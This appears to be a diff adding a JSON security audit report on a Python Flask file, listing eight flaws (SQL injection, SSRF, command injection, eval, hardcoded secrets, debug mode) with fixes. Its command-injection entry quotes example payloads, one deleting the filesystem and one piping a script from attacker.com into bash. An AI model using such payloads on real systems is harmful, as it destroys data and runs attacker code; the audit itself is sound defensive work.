@@ -1,0 +1,91 @@
+{
+  "summary": {
+    "total_vulnerabilities": 8,
+    "critical": 3,
+    "high": 3,
+    "medium": 1,
+    "low": 1
+  },
+  "details": [
+    {
+      "id": 1,
+      "file": "inputs.py",
+      "line_numbers": [20, 21],
+      "vulnerability_type": "SQL Injection",
+      "severity": "Critical",
+      "description": "The application constructs SQL queries using string formatting with user-supplied input (username). An attacker can inject malicious SQL code to bypass authentication, extract sensitive data, modify database records, or execute arbitrary SQL commands.",
+      "fix_explanation": "Replaced string concatenation with parameterized queries using the '?' placeholder. The username is now passed as a tuple parameter to cursor.execute(), which properly escapes and sanitizes the input, preventing SQL injection attacks.",
+      "secure_code_snippet": "query = \"SELECT id, name, email FROM users WHERE name = ?\"\ncursor.execute(query, (username,))"
+    },
+    {
+      "id": 2,
+      "file": "inputs.py",
+      "line_numbers": [26, 27],
+      "vulnerability_type": "Server-Side Request Forgery (SSRF)",
+      "severity": "High",
+      "description": "The fetch_remote_resource function accepts arbitrary URLs from user input without validation. Attackers can abuse this to scan internal networks, access cloud metadata endpoints (AWS, Azure, GCP), or interact with internal services that should not be accessible from the internet.",
+      "fix_explanation": "Implemented URL validation with multiple security controls: (1) Only HTTPS protocol is allowed, (2) Domain whitelist restricts requests to trusted hosts only, (3) SSL certificate verification is enforced, (4) Request timeout prevents hanging connections. The urlparse function validates URL structure before making requests.",
+      "secure_code_snippet": "parsed = urlparse(url)\nif parsed.scheme != \"https\":\n    raise ValueError(\"Only HTTPS URLs are allowed\")\nif parsed.hostname not in ALLOWED_DOMAINS:\n    raise ValueError(f\"Domain {parsed.hostname} is not whitelisted\")\nres = requests.get(url, timeout=5, verify=True)"
+    },
+    {
+      "id": 3,
+      "file": "inputs.py",
+      "line_numbers": [32],
+      "vulnerability_type": "Command Injection",
+      "severity": "Critical",
+      "description": "The run_backup function uses os.system() with unsanitized user input (filename). An attacker can inject shell commands by providing malicious input like 'file.txt; rm -rf /' or 'file.txt && curl attacker.com/steal.sh | bash', leading to arbitrary command execution on the server.",
+      "fix_explanation": "Replaced os.system() with subprocess.run() using shell=False, which prevents shell interpretation of special characters. Added strict filename validation using regex (only alphanumeric, dash, underscore, dot allowed). Commands are passed as a list of arguments, not a string, preventing command injection. Added timeout protection against DoS.",
+      "secure_code_snippet": "if not re.match(r'^[a-zA-Z0-9_\\-\\.]+$', filename):\n    raise ValueError(\"Invalid filename\")\nsubprocess.run(\n    [\"tar\", \"-czf\", \"backup.tar.gz\", filename],\n    check=True,\n    shell=False,\n    timeout=30\n)"
+    },
+    {
+      "id": 4,
+      "file": "inputs.py",
+      "line_numbers": [36, 37, 38, 39],
+      "vulnerability_type": "Code Injection via eval()",
+      "severity": "Critical",
+      "description": "The load_config function uses eval() as a fallback when JSON parsing fails. eval() executes arbitrary Python code, allowing attackers to execute any Python command on the server, including importing modules, reading files, establishing reverse shells, or compromising the entire system.",
+      "fix_explanation": "Completely removed the eval() fallback. The function now only accepts valid JSON input and raises a descriptive ValueError with json.JSONDecodeError details if parsing fails. This eliminates code injection while maintaining proper error handling and feedback.",
+      "secure_code_snippet": "try:\n    return json.loads(config_str)\nexcept json.JSONDecodeError as e:\n    raise ValueError(f\"Invalid JSON configuration: {str(e)}\")"
+    },
+    {
+      "id": 5,
+      "file": "inputs.py",
+      "line_numbers": [8],
+      "vulnerability_type": "Hardcoded API Key",
+      "severity": "High",
+      "description": "The THIRD_PARTY_API_KEY is hardcoded directly in the source code. This exposes the secret to anyone with access to the codebase, version control history, or deployed binaries. Compromised API keys can lead to unauthorized access, data breaches, or financial charges.",
+      "fix_explanation": "Replaced hardcoded value with os.environ.get() to load the API key from environment variables. Environment variables should be set in the deployment environment (docker, kubernetes, systemd, etc.) or loaded from a secure secrets management system (HashiCorp Vault, AWS Secrets Manager, etc.). The secret is never committed to version control.",
+      "secure_code_snippet": "THIRD_PARTY_API_KEY = os.environ.get(\"THIRD_PARTY_API_KEY\", \"\")"
+    },
+    {
+      "id": 6,
+      "file": "inputs.py",
+      "line_numbers": [10],
+      "vulnerability_type": "Hardcoded Database Password",
+      "severity": "High",
+      "description": "The DB_PASSWORD is hardcoded in plain text within the source code. This violates security best practices and exposes database credentials to unauthorized users. Attackers with code access can directly connect to the database, steal data, or cause damage.",
+      "fix_explanation": "Replaced hardcoded password with os.environ.get() to retrieve credentials from environment variables. Database passwords should be stored securely in environment configuration, secrets management systems, or encrypted configuration files. Never store passwords in source code or version control.",
+      "secure_code_snippet": "DB_PASSWORD = os.environ.get(\"DB_PASSWORD\", \"\")"
+    },
+    {
+      "id": 7,
+      "file": "inputs.py",
+      "line_numbers": [12],
+      "vulnerability_type": "Hardcoded JWT Secret",
+      "severity": "High",
+      "description": "The JWT_SECRET is hardcoded, making it visible to anyone with access to the source code. JWT secrets are used for signing and verifying authentication tokens. A compromised secret allows attackers to forge valid tokens, impersonate users, and bypass authentication.",
+      "fix_explanation": "Replaced hardcoded secret with os.environ.get() to load from environment variables. JWT secrets must be long, random, and stored securely outside the codebase. Use cryptographically secure random generation (e.g., secrets.token_hex(32)) and rotate secrets periodically.",
+      "secure_code_snippet": "JWT_SECRET = os.environ.get(\"JWT_SECRET\", \"\")"
+    },
+    {
+      "id": 8,
+      "file": "inputs.py",
+      "line_numbers": [66],
+      "vulnerability_type": "Debug Mode Enabled in Production",
+      "severity": "Medium",
+      "description": "Flask's debug mode is enabled (debug=True), which exposes detailed error messages, source code, and an interactive debugger console to users. This information disclosure can help attackers understand the application's internals and identify additional vulnerabilities.",
+      "fix_explanation": "Changed debug=False to disable debug mode. Also added explicit host='127.0.0.1' to bind only to localhost (preventing external access during development) and port=5000 for clarity. In production, use a production-grade WSGI server (gunicorn, uWSGI) instead of Flask's development server.",
+      "secure_code_snippet": "app.run(debug=False, host=\"127.0.0.1\", port=5000)"
+    }
+  ]
+}
